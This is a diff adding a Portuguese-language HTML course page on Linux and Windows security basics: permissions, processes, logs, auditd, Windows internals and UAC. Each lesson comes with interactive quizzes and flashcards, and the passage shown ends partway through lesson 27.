@@ -1,0 +1,1940 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Módulo 2: Sistemas Operacionais e Hardening (23 a 40)</title>
+    <style>
+        /* --- 1. CSS CONSOLIDADO --- */
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f4f7f6;
+            color: #333;
+            line-height: 1.6;
+            margin: 0;
+            padding: 0;
+            display: flex;
+        }
+
+        header {
+            background-color: #004d40;
+            color: white;
+            padding: 20px;
+            text-align: center;
+            border-bottom: 5px solid #00c853;
+            position: fixed;
+            top: 0;
+            width: 100%;
+            z-index: 1000;
+        }
+
+        header h1 {
+            margin: 0;
+            font-size: 1.8em;
+        }
+        
+        /* Layout Principal */
+        .sidebar {
+            width: 280px;
+            background-color: #333;
+            color: white;
+            padding-top: 150px; /* Espaço para o header fixo */
+            position: fixed;
+            height: 100%;
+            overflow-y: auto;
+            box-shadow: 2px 0 5px rgba(0, 0, 0, 0.2);
+        }
+
+        .sidebar h3 {
+            padding: 0 20px;
+            margin-top: 10px;
+            border-bottom: 1px solid #444;
+            padding-bottom: 5px;
+        }
+
+        .sidebar ul {
+            list-style: none;
+            padding: 0;
+        }
+
+        .sidebar ul li a {
+            display: block;
+            padding: 10px 20px;
+            text-decoration: none;
+            color: #ccc;
+            border-left: 5px solid transparent;
+            transition: all 0.3s;
+        }
+
+        .sidebar ul li a:hover {
+            background-color: #444;
+            color: white;
+            border-left: 5px solid #00c853;
+        }
+
+        .sidebar ul li a.active {
+            background-color: #005f52;
+            color: white;
+            border-left: 5px solid #00c853;
+            font-weight: bold;
+        }
+
+        main {
+            margin-left: 280px; /* Compensar a largura do sidebar */
+            padding: 150px 40px 40px 40px; /* Espaço para o header fixo */
+            flex-grow: 1;
+        }
+
+        section {
+            background: white;
+            padding: 25px;
+            border-radius: 8px;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+            margin-bottom: 30px;
+        }
+
+        h2 {
+            color: #004d40;
+            border-bottom: 2px solid #00c853;
+            padding-bottom: 10px;
+            margin-top: 0;
+        }
+
+        h3 {
+            color: #00796b;
+            margin-top: 20px;
+        }
+
+        p, ul, ol, table {
+            margin-bottom: 15px;
+        }
+
+        /* Tabelas */
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 20px 0;
+            background-color: #f9f9f9;
+        }
+        table th, table td {
+            border: 1px solid #ddd;
+            padding: 12px;
+            text-align: left;
+        }
+        table th {
+            background-color: #00897b;
+            color: white;
+            font-weight: bold;
+        }
+
+        /* Código */
+        code, pre {
+            background-color: #e0e0e0;
+            padding: 2px 4px;
+            border-radius: 3px;
+            font-family: 'Consolas', 'Courier New', monospace;
+            display: block;
+            white-space: pre-wrap;
+        }
+        pre {
+            padding: 10px;
+            margin: 15px 0;
+            border-left: 5px solid #00c853;
+        }
+
+        /* QUIZ */
+        #quiz-container {
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+        .question {
+            border: 1px solid #ccc;
+            padding: 15px;
+            border-radius: 6px;
+        }
+        .options button {
+            background-color: #00897b;
+            color: white;
+            border: none;
+            padding: 10px 15px;
+            margin: 5px;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        .options button:hover:not(:disabled) {
+            background-color: #004d40;
+        }
+        .options button:disabled {
+            cursor: not-allowed;
+            opacity: 0.7;
+        }
+        .feedback {
+            margin-top: 10px;
+            font-weight: bold;
+        }
+
+        /* FLASHCARDS */
+        #flashcard-container {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 20px;
+            perspective: 1000px;
+        }
+        .flashcard {
+            width: 250px;
+            height: 150px;
+            position: relative;
+            transform-style: preserve-3d;
+            transition: transform 0.6s;
+            cursor: pointer;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+        }
+        .flashcard.flipped {
+            transform: rotateY(180deg);
+        }
+        .front, .back {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            backface-visibility: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 8px;
+            font-size: 1.1em;
+            text-align: center;
+            padding: 10px;
+        }
+        .front {
+            background-color: #00c853;
+            color: white;
+            z-index: 2;
+        }
+        .back {
+            background-color: #fff;
+            color: #333;
+            border: 2px solid #00c853;
+            transform: rotateY(180deg);
+        }
+
+        /* Navegação da Aula */
+        .lesson-nav {
+            margin-top: 20px;
+            display: flex;
+            justify-content: space-between;
+        }
+        .lesson-nav button {
+            background-color: #004d40;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        .lesson-nav button:hover {
+            background-color: #00251a;
+        }
+        .lesson-nav button:disabled {
+            background-color: #ccc;
+            cursor: not-allowed;
+        }
+
+        /* Esconder Aulas */
+        .lesson-content {
+            display: none;
+        }
+        .lesson-content.active {
+            display: block;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>Módulo 2: Sistemas Operacionais e Hardening (Aulas 23 a 40)</h1>
+        <p>A aluna Márcia no caminho para o domínio absoluto.</p>
+    </header>
+
+    <div class="sidebar">
+        <h3>Aulas do Módulo 2</h3>
+        <ul id="lesson-list">
+            </ul>
+    </div>
+
+    <main>
+        <div id="lesson-container">
+            <div id="lesson-23" class="lesson-content">
+                <h2>💻 Aula 23/200: Gestão de Usuários e Permissões no Linux</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno dominará o sistema de gerenciamento de usuários, grupos e o modelo de permissões (rwx) no Linux, um ponto de falha crítica em sistemas mal configurados.</p>
+                </section>
+                <section id="content-23">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O controle de acesso é a base da segurança no Linux. O sistema usa um modelo rigoroso baseado em três identidades e três tipos de permissões.</p>
+                    
+                    <h4>1. Identidades e Grupos</h4>
+                    <p>Todo arquivo e diretório pertence a um <strong>Dono</strong> (User) e a um <strong>Grupo</strong>.</p>
+                    <ul>
+                        <li><strong>Dono (User):</strong> A pessoa que criou o arquivo ou o administrador que alterou a propriedade.</li>
+                        <li><strong>Grupo (Group):</strong> Um conjunto de usuários que compartilham permissões de acesso ao arquivo.</li>
+                        <li><strong>Outros (Others):</strong> Qualquer pessoa que não seja o Dono e não pertença ao Grupo.</li>
+                    </ul>
+                    <p><strong>Comandos Essenciais de Gerenciamento:</strong></p>
+                    <ul>
+                        <li><code>useradd</code> ou <code>adduser</code>: Cria um novo usuário.</li>
+                        <li><code>usermod</code>: Modifica as propriedades de um usuário (ex: adicionar a um grupo).</li>
+                        <li><code>passwd</code>: Define ou altera a senha do usuário.</li>
+                        <li><code>chown</code>: Altera o <strong>Dono</strong> e/ou o <strong>Grupo</strong> de um arquivo.</li>
+                        <li><code>chgrp</code>: Altera apenas o <strong>Grupo</strong> de um arquivo.</li>
+                    </ul>
+                    
+                    <h4>2. O Modelo de Permissões (rwx)</h4>
+                    <p>As permissões são representadas por 10 caracteres (<code>-rwxrwxrwx</code>). Os primeiros nove caracteres (em três blocos de três) definem as permissões para o <strong>Dono</strong>, o <strong>Grupo</strong> e <strong>Outros</strong>.</p>
+                    <table>
+                        <thead>
+                            <tr>
+                                <th>Permissão</th>
+                                <th>Símbolo</th>
+                                <th>Valor Numérico (Octal)</th>
+                            </tr>
+                        </thead>
+                        <tbody>
+                            <tr>
+                                <td><strong>Leitura</strong></td>
+                                <td><code>r</code></td>
+                                <td>4</td>
+                            </tr>
+                            <tr>
+                                <td><strong>Escrita</strong></td>
+                                <td><code>w</code></td>
+                                <td>2</td>
+                            </tr>
+                            <tr>
+                                <td><strong>Execução</strong></td>
+                                <td><code>x</code></td>
+                                <td>1</td>
+                            </tr>
+                        </tbody>
+                    </table>
+                    <p><strong>Exemplo de Permissão:</strong> Um arquivo com permissão <code>rwxr-x---</code> significa: <strong>Dono</strong> (rwx = 7), <strong>Grupo</strong> (r-x = 5), <strong>Outros</strong> (--- = 0). Permissão Octal: 750.</p>
+                    
+                    <h4>3. Alterando Permissões (chmod)</h4>
+                    <p>O comando <code>chmod</code> (<em>change mode</em>) é usado para alterar as permissões, geralmente no formato octal (numérico) ou simbólico:</p>
+                    <ul>
+                        <li><strong>Numérico (Octal):</strong> É o mais preciso. Para dar permissão total ao Dono, leitura e execução ao Grupo, e nada a Outros: <code>chmod 750 nome_do_arquivo</code>.</li>
+                        <li><strong>Simbólico:</strong> Usa as letras <code>u</code> (user/dono), <code>g</code> (group), <code>o</code> (others) e <code>a</code> (all). Exemplo: Para remover a permissão de escrita (<code>w</code>) de todos: <code>chmod a-w nome_do_arquivo</code>.</li>
+                    </ul>
+                    <p><strong>Regra de Ouro da Segurança (Princípio do Menor Privilégio):</strong> Nenhuma identidade (usuário, grupo ou "outros") deve ter mais permissões do que o absolutamente necessário para sua função.</p>
+                </section>
+                <section id="quiz-23">
+                    <h3>🧠 Quiz da Aula 23</h3>
+                    <div id="quiz-container-23" class="quiz-container">
+                        <div class="question" data-question-id="Q23-Q1">
+                            <p><strong>Q1:</strong> Qual é o valor numérico (octal) que corresponde à permissão de Leitura e Escrita (<code>rw-</code>) no Linux?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q23-Q1', 'A')">A) 7</button>
+                                <button onclick="checkAnswer('Q23-Q1', 'B')">B) 5</button>
+                                <button onclick="checkAnswer('Q23-Q1', 'C')">C) 6</button>
+                                <button onclick="checkAnswer('Q23-Q1', 'D')">D) 3</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q23-Q2">
+                            <p><strong>Q2:</strong> Qual comando Linux é usado especificamente para alterar o Dono e o Grupo de um arquivo?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q23-Q2', 'A')">A) <code>chmod</code></button>
+                                <button onclick="checkAnswer('Q23-Q2', 'B')">B) <code>usermod</code></button>
+                                <button onclick="checkAnswer('Q23-Q2', 'C')">C) <code>chown</code></button>
+                                <button onclick="checkAnswer('Q23-Q2', 'D')">D) <code>chgrp</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q23-Q3">
+                            <p><strong>Q3:</strong> Se as permissões de um arquivo são configuradas como 700 (numérico), quem tem permissão para Escrever (<code>w</code>) nele?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q23-Q3', 'A')">A) Apenas o Grupo</button>
+                                <button onclick="checkAnswer('Q23-Q3', 'B')">B) O Grupo e Outros</button>
+                                <button onclick="checkAnswer('Q23-Q3', 'C')">C) Apenas o Dono</button>
+                                <button onclick="checkAnswer('Q23-Q3', 'D')">D) Todos (Dono, Grupo e Outros)</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-23">
+                    <h3>🃏 Flashcards da Aula 23</h3>
+                    <div id="flashcard-container-23" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Permissão Octal 7</div><div class="back">Corresponde a <code>rwx</code> (Leitura, Escrita e Execução).</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front"><code>chmod</code></div><div class="back">Comando usado para alterar as permissões de acesso de arquivos e diretórios.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Princípio do Menor Privilégio</div><div class="back">Regra de segurança que limita as permissões de um usuário ao mínimo necessário para o trabalho.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(22)" disabled>← Aula Anterior</button>
+                    <button onclick="showLesson(24)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-24" class="lesson-content">
+                <h2>💻 Aula 24/200: Serviços e Processos no Linux</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno aprenderá a monitorar e gerenciar serviços e processos em execução, identificando quais estão escutando conexões (e possivelmente vulneráveis), uma etapa crucial no reconhecimento.</p>
+                </section>
+                <section id="content-24">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>Um sistema Linux executa inúmeros processos (instâncias de programas) para realizar suas tarefas. Alguns processos são serviços de rede, que são alvos primários de um atacante.</p>
+
+                    <h4>1. Gerenciamento de Processos (ps, top)</h4>
+                    <p>Um processo é identificado por um número único, o <strong>PID</strong> (<em>Process ID</em>).</p>
+                    <ul>
+                        <li><strong><code>ps aux</code>:</strong> O comando mais comum para listar todos os processos atualmente em execução no sistema.</li>
+                        <li><strong><code>top</code> ou <code>htop</code>:</strong> Exibe em tempo real os processos que mais consomem CPU e memória. Essencial para identificar processos maliciosos.</li>
+                        <li><strong><code>kill</code>:</strong> Envia um sinal a um processo para encerrá-lo. <code>kill -9 PID</code> mata o processo forçadamente (SIGKILL).</li>
+                    </ul>
+
+                    <h4>2. Gerenciamento de Serviços (systemctl, service)</h4>
+                    <p>Serviços são processos que rodam em segundo plano (<em>daemons</em>). Sistemas modernos usam o <strong>systemd</strong>, acessível via <code>systemctl</code>.</p>
+                    <table>
+                        <thead>
+                            <tr><th>Comando <code>systemctl</code></th><th>Função</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong><code>systemctl status nome_do_servico</code></strong></td><td>Verifica o status do serviço.</td></tr>
+                            <tr><td><strong><code>systemctl stop nome_do_servico</code></strong></td><td>Para o serviço.</td></tr>
+                            <tr><td><strong><code>systemctl disable nome_do_servico</code></strong></td><td>Impede o serviço de iniciar automaticamente (Hardening).</td></tr>
+                        </tbody>
+                    </table>
+
+                    <h4>3. Inspeção de Rede (netstat, ss)</h4>
+                    <p>Para o <em>Hacker</em> Ético, o mais importante é saber quais serviços estão <strong>"escutando"</strong> por conexões de rede:</p>
+                    <ul>
+                        <li><strong><code>netstat -tuln</code> ou <code>ss -tuln</code>:</strong> Lista todas as portas que estão abertas e escutando (listening) por conexões TCP (<code>t</code>) ou UDP (<code>u</code>).</li>
+                        <li><strong>Segurança:</strong> Se um serviço que não deveria estar acessível externamente estiver listado, isso representa uma <strong>vulnerabilidade</strong> crítica de exposição.</li>
+                    </ul>
+                </section>
+                <section id="quiz-24">
+                    <h3>🧠 Quiz da Aula 24</h3>
+                    <div id="quiz-container-24" class="quiz-container">
+                        <div class="question" data-question-id="Q24-Q1">
+                            <p><strong>Q1:</strong> Qual comando exibe uma lista de processos no Linux, em tempo real, priorizando os que mais consomem recursos?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q24-Q1', 'A')">A) <code>ps aux</code></button>
+                                <button onclick="checkAnswer('Q24-Q1', 'B')">B) <code>top</code> ou <code>htop</code></button>
+                                <button onclick="checkAnswer('Q24-Q1', 'C')">C) <code>systemctl status</code></button>
+                                <button onclick="checkAnswer('Q24-Q1', 'D')">D) <code>netstat -tuln</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q24-Q2">
+                            <p><strong>Q2:</strong> Em um cenário de segurança, qual argumento do comando <code>kill</code> é usado para encerrar um processo de forma forçada e imediata?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q24-Q2', 'A')">A) <code>kill -1 PID</code></button>
+                                <button onclick="checkAnswer('Q24-Q2', 'B')">B) <code>kill -9 PID</code></button>
+                                <button onclick="checkAnswer('Q24-Q2', 'C')">C) <code>kill -SIGTERM PID</code></button>
+                                <button onclick="checkAnswer('Q24-Q2', 'D')">D) <code>kill -stop PID</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q24-Q3">
+                            <p><strong>Q3:</strong> Qual combinação de argumentos no comando <code>netstat</code> (ou <code>ss</code>) é essencial para um pentester verificar quais portas TCP e UDP estão abertas e aguardando conexões?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q24-Q3', 'A')">A) <code>-anx</code></button>
+                                <button onclick="checkAnswer('Q24-Q3', 'B')">B) <code>-rwx</code></button>
+                                <button onclick="checkAnswer('Q24-Q3', 'C')">C) <code>-tuln</code></button>
+                                <button onclick="checkAnswer('Q24-Q3', 'D')">D) <code>-psg</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-24">
+                    <h3>🃏 Flashcards da Aula 24</h3>
+                    <div id="flashcard-container-24" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">PID</div><div class="back"><em>Process ID</em> (Identificador único de um processo em execução).</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front"><code>systemctl disable</code></div><div class="back">Comando que impede um serviço de iniciar automaticamente na inicialização (Hardening).</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Serviço/Daemon</div><div class="back">Processo que roda em segundo plano para fornecer funcionalidades.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(23)">← Aula Anterior</button>
+                    <button onclick="showLesson(25)">Próxima Aula →</button>
+                </div>
+            </div>
+            
+            <div id="lesson-25" class="lesson-content">
+                <h2>💻 Aula 25/200: Logs e Auditoria no Linux</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno compreenderá a importância dos Logs de segurança, saberá onde encontrá-los e como filtrar informações relevantes para identificar tentativas de invasão e atividades suspeitas.</p>
+                </section>
+                <section id="content-25">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>Os Logs (registros de eventos) são a <strong>memória do sistema</strong>. Eles são cruciais para a defesa (<em>Blue Team</em>) e para entender as ações de um atacante (<em>Red Team</em>) após uma intrusão.</p>
+
+                    <h4>1. Localização Padrão dos Logs</h4>
+                    <p>A maioria dos logs do sistema Linux está armazenada no diretório <strong><code>/var/log/</code></strong>.</p>
+                    <table>
+                        <thead>
+                            <tr><th>Arquivo de Log</th><th>Relevância para Segurança</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong><code>/var/log/syslog</code></strong></td><td>Mensagens gerais do sistema (Kernel, inicialização, etc.).</td></tr>
+                            <tr><td><strong><code>/var/log/auth.log</code></strong> (ou <code>secure</code>)</td><td><strong>CRUCIAL</strong> para detectar ataques de força bruta, tentativas de login e falhas de autenticação (SSH, Sudo).</td></tr>
+                            <tr><td><strong><code>/var/log/apache2/access.log</code></strong></td><td>Registra cada acesso a um servidor web (Detecção de varreduras).</td></tr>
+                        </tbody>
+                    </table>
+
+                    <h4>2. Análise e Monitoramento de Logs (tail, grep)</h4>
+                    <ul>
+                        <li><strong><code>tail -f nome_do_arquivo</code>:</strong> Exibe o final de um arquivo e continua mostrando novas linhas à medida que são adicionadas (<em>follow</em>). Essencial para monitorar em tempo real. Ex: <code>tail -f /var/log/auth.log</code>.</li>
+                        <li><strong><code>grep</code> para Filtragem Específica:</strong> Usado para extrair linhas que contenham palavras-chave de segurança. Ex: <code>grep "Failed password" /var/log/auth.log</code>.</li>
+                    </ul>
+
+                    <h4>3. Auditoria (auditd)</h4>
+                    <p>Sistemas de auditoria mais avançados, como o <strong>auditd</strong>, permitem configurar regras específicas para registrar atividades de segurança de alto nível:</p>
+                    <ul>
+                        <li>Qualquer acesso a arquivos críticos (ex: <code>/etc/passwd</code>).</li>
+                        <li>Uso de comandos privilegiados (ex: <code>sudo</code>).</li>
+                    </ul>
+                    <p><strong>Importância:</strong> A auditoria permite criar uma trilha forense detalhada.</p>
+                </section>
+                <section id="quiz-25">
+                    <h3>🧠 Quiz da Aula 25</h3>
+                    <div id="quiz-container-25" class="quiz-container">
+                        <div class="question" data-question-id="Q25-Q1">
+                            <p><strong>Q1:</strong> Qual comando é mais eficiente para monitorar um arquivo de log <em>em tempo real</em>, mostrando novas linhas à medida que são adicionadas?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q25-Q1', 'A')">A) <code>cat -f</code></button>
+                                <button onclick="checkAnswer('Q25-Q1', 'B')">B) <code>tail -f</code></button>
+                                <button onclick="checkAnswer('Q25-Q1', 'C')">C) <code>grep -f</code></button>
+                                <button onclick="checkAnswer('Q25-Q1', 'D')">D) <code>less</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q25-Q2">
+                            <p><strong>Q2:</strong> Qual arquivo de log Linux é <strong>CRUCIAL</strong> para detectar ataques de força bruta ou falhas de login (ex: via SSH)?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q25-Q2', 'A')">A) <code>/var/log/syslog</code></button>
+                                <button onclick="checkAnswer('Q25-Q2', 'B')">B) <code>/var/log/auth.log</code> (ou <code>secure</code>)</button>
+                                <button onclick="checkAnswer('Q25-Q2', 'C')">C) <code>/var/log/kern.log</code></button>
+                                <button onclick="checkAnswer('Q25-Q2', 'D')">D) <code>/var/log/dmesg</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q25-Q3">
+                            <p><strong>Q3:</strong> Qual recurso avançado permite configurar regras específicas para registrar acessos a arquivos críticos ou uso de comandos privilegiados, criando uma trilha forense?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q25-Q3', 'A')">A) <code>grep -R</code></button>
+                                <button onclick="checkAnswer('Q25-Q3', 'B')">B) Logrotate</button>
+                                <button onclick="checkAnswer('Q25-Q3', 'C')">C) <code>auditd</code></button>
+                                <button >>D) <code>syslog-ng</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-25">
+                    <h3>🃏 Flashcards da Aula 25</h3>
+                    <div id="flashcard-container-25" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front"><code>/var/log/</code></div><div class="back">Diretório padrão no Linux onde a maioria dos logs do sistema é armazenada.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front"><code>tail -f</code></div><div class="back">Comando para monitorar o final de um log, exibindo dados em tempo real.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Trilha Forense</div><div class="back">Registro detalhado de eventos e atividades (usando logs e auditoria) para reconstruir uma intrusão.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(24)">← Aula Anterior</button>
+                    <button onclick="showLesson(26)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-26" class="lesson-content">
+                <h2>💻 Aula 26/200: O Interno do Windows (Estrutura e Kernel)</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno explorará a arquitetura interna do Windows, entendendo como o sistema operacional lida com processos, memória e como ele se diferencia fundamentalmente do Linux.</p>
+                </section>
+                <section id="content-26">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>Embora o Linux domine servidores, o Windows é o sistema operacional cliente mais usado, tornando-o um alvo principal. Para invadir ou proteger, é preciso conhecer sua estrutura.</p>
+
+                    <h4>1. Arquitetura Híbrida do Windows NT</h4>
+                    <p>O Windows usa uma arquitetura de <strong>Kernel Híbrido</strong>, dividida em Modo Kernel e Modo Usuário.</p>
+                    <ul>
+                        <li><strong>Modo Kernel (Núcleo):</strong> Ambiente mais protegido, acesso total ao <em>hardware</em>. Falhas aqui causam a <strong>BSOD</strong> (<em>Blue Screen of Death</em>). O <strong>HAL</strong> (<em>Hardware Abstraction Layer</em>) atua aqui. </li>
+                        <li><strong>Modo Usuário:</strong> Ambiente menos privilegiado, onde a maioria das aplicações roda. Um erro aqui geralmente só trava o programa.</li>
+                    </ul>
+
+                    <h4>2. O Registro (Registry)</h4>
+                    <p>O <strong>Registro do Windows</strong> é uma base de dados hierárquica central que armazena configurações de baixo nível para o sistema, <em>hardware</em> e usuários.</p>
+                    <ul>
+                        <li><strong>Segurança:</strong> É um alvo frequente de <em>malware</em> e um local crucial para a <strong>Persistência</strong> (garantir que o <em>malware</em> inicie com o sistema) e <strong>Coleta de Informações</strong>.</li>
+                    </ul>
+
+                    <h4>3. Processos Chave (LSASS)</h4>
+                    <p>O processo <strong>LSASS</strong> (<em>Local Security Authority Subsystem Service</em>) é extremamente sensível, pois armazena credenciais de usuários logados em memória. É um alvo de alta prioridade para ataques como <em>Pass-the-Hash</em> e ferramentas como <strong>Mimikatz</strong>.</p>
+                </section>
+                <section id="quiz-26">
+                    <h3>🧠 Quiz da Aula 26</h3>
+                    <div id="quiz-container-26" class="quiz-container">
+                        <div class="question" data-question-id="Q26-Q1">
+                            <p><strong>Q1:</strong> Qual é o nome da base de dados hierárquica central no Windows que armazena configurações de baixo nível e é um alvo principal para persistência de <em>malware</em>?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q26-Q1', 'A')">A) Group Policy</button>
+                                <button onclick="checkAnswer('Q26-Q1', 'B')">B) Active Directory</button>
+                                <button onclick="checkAnswer('Q26-Q1', 'C')">C) Registro (Registry)</button>
+                                <button onclick="checkAnswer('Q26-Q1', 'D')">D) Task Manager</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q26-Q2">
+                            <p><strong>Q2:</strong> Qual componente no Modo Kernel do Windows atua como tradutor entre o Kernel e o <em>hardware</em>?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q26-Q2', 'A')">A) Win32 Subsystem</button>
+                                <button onclick="checkAnswer('Q26-Q2', 'B')">B) System Service Dispatcher</button>
+                                <button onclick="checkAnswer('Q26-Q2', 'C')">C) Security Reference Monitor</button>
+                                <button onclick="checkAnswer('Q26-Q2', 'D')">D) HAL (Hardware Abstraction Layer)</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q26-Q3">
+                            <p><strong>Q3:</strong> Qual processo do Windows é um alvo sensível por armazenar credenciais de usuários logados em memória, sendo explorado por ferramentas como Mimikatz?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q26-Q3', 'A')">A) <code>winlogon.exe</code></button>
+                                <button onclick="checkAnswer('Q26-Q3', 'B')">B) <code>smss.exe</code></button>
+                                <button onclick="checkAnswer('Q26-Q3', 'C')">C) <code>LSASS.exe</code></button>
+                                <button onclick="checkAnswer('Q26-Q3', 'D')">D) <code>svchost.exe</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-26">
+                    <h3>🃏 Flashcards da Aula 26</h3>
+                    <div id="flashcard-container-26" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Modo Kernel</div><div class="back">Nível mais protegido do Windows; acesso total ao <em>hardware</em>; falhas causam BSOD.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">LSASS</div><div class="back">Processo sensível que armazena credenciais em memória (alvo de coleta de credenciais).</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Registro (Registry)</div><div class="back">Base de dados central para configurações do Windows, alvo comum para persistência de <em>malware</em>.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(25)">← Aula Anterior</button>
+                    <button onclick="showLesson(27)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-27" class="lesson-content">
+                <h2>💻 Aula 27/200: Gestão de Usuários e Permissões no Windows</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno comparará o modelo de permissões do Windows (ACL e NTFS) com o Linux e aprenderá a gerenciar contas de usuário, entendendo o papel do UAC na segurança.</p>
+                </section>
+                <section id="content-27">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O Windows gerencia usuários e permissões usando <strong>SIDs</strong> e <strong>ACLs</strong> aplicadas ao sistema de arquivos <strong>NTFS</strong>.</p>
+
+                    <h4>1. SIDs e Contas de Usuário</h4>
+                    <p>Cada usuário, grupo e recurso no Windows tem um <strong>SID</strong> (<em>Security Identifier</em>) único, que é o verdadeiro identificador de segurança.</p>
+                    <ul>
+                        <li><strong>Contas Locais:</strong> Gerenciadas no computador individual.</li>
+                        <li><strong>Contas de Domínio:</strong> Gerenciadas pelo <strong>Active Directory</strong>.</li>
+                    </ul>
+
+                    <h4>2. Permissões NTFS e ACLs</h4>
+                    <ul>
+                        <li><strong>NTFS:</strong> O sistema de arquivos do Windows que suporta permissões de segurança.</li>
+                        <li><strong>ACL</strong> (<em>Access Control List</em>): Uma lista associada a cada objeto (arquivo, pasta) que define quem (qual SID) pode fazer o quê.</li>
+                        <li><strong>Permissões Comuns:</strong> Controle Total, Modificar, Leitura e Execução.</li>
+                    </ul>
+
+                    <h4>3. Controle de Conta de Usuário (UAC)</h4>
+                    <p>O <strong>UAC</strong> (<em>User Account Control</em>) é uma medida de segurança para limitar as ações do <em>malware</em>.</p>
+                    <ul>
+                        <li><strong>Funcionamento:</strong> Mesmo um administrador usa um <strong>token de usuário padrão</strong> para tarefas diárias. Para tarefas administrativas, o UAC exige um <strong>prompt de elevação</strong>. </li>
+                        <li><strong>Vulnerabilidade:</strong> Se um atacante conseguir sequestrar o processo de elevação (<em>UAC Bypass</em>), ele pode obter privilégios de administrador sem interação.</li>
+                    </ul>
+                </section>
+                <section id="quiz-27">
+                    <h3>🧠 Quiz da Aula 27</h3>
+                    <div id="quiz-container-27" class="quiz-container">
+                        <div class="question" data-question-id="Q27-Q1">
+                            <p><strong>Q1:</strong> O que o UAC exige que um usuário administrador faça antes de executar tarefas privilegiadas?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q27-Q1', 'A')">A) Reiniciar o sistema</button>
+                                <button onclick="checkAnswer('Q27-Q1', 'B')">B) Confirmar a ação em um prompt de elevação</button>
+                                <button onclick="checkAnswer('Q27-Q1', 'C')">C) Alterar o SID da conta</button>
